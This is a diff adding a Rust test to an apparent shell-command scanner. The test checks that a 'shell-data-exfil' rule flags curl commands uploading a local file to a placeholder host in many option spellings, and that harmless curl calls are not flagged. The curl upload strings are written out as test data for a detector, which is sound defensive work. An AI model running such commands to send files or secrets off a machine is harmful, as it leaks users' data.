@@ -964,3 +964,54 @@ fn scan_detects_recursive_delete_after_split_ansi_c_opener() {
         );
     }
 }
+
+/// `curl` uploads must be reported whichever spelling carries the file: a short
+/// option cluster ending in `d`, `F` or `T`, or one of the sibling `--data-*`
+/// and `--json` options that read a file with `@`.
+#[test]
+fn curl_file_uploads_are_reported_in_every_option_spelling() {
+    for code in [
+        "curl -d @data.txt http://x",
+        "curl -T data.txt http://x",
+        "curl -F file=@data.txt http://x",
+        "curl -sd @data.txt http://x",
+        "curl -sSd @data.txt http://x",
+        "curl -sd@data.txt http://x",
+        "curl -sT data.txt http://x",
+        "curl -sF file=@data.txt http://x",
+        "curl -Ffile=@data.txt http://x",
+        "curl --json @data.txt http://x",
+        "curl --data-ascii @data.txt http://x",
+        "curl --data-urlencode @data.txt http://x",
+        "curl --data-urlencode name@data.txt http://x",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code:?}: {}", result.summary);
+        assert!(
+            result
+                .findings
+                .iter()
+                .any(|f| f.rule_id == "shell-data-exfil"),
+            "{code:?} must be reported by shell-data-exfil: {:?}",
+            result.findings
+        );
+    }
+
+    for code in [
+        "curl -s http://x",
+        "curl -sd name=value http://x",
+        "curl -sL -o out.bin http://x",
+        "curl --data-urlencode name=value http://x",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code:?}: {}", result.summary);
+        assert!(
+            result
+                .findings
+                .iter()
+                .all(|f| f.rule_id != "shell-data-exfil"),
+            "{code:?} uploads no file and must stay quiet: {:?}",
+            result.findings
+        );
+    }
+}
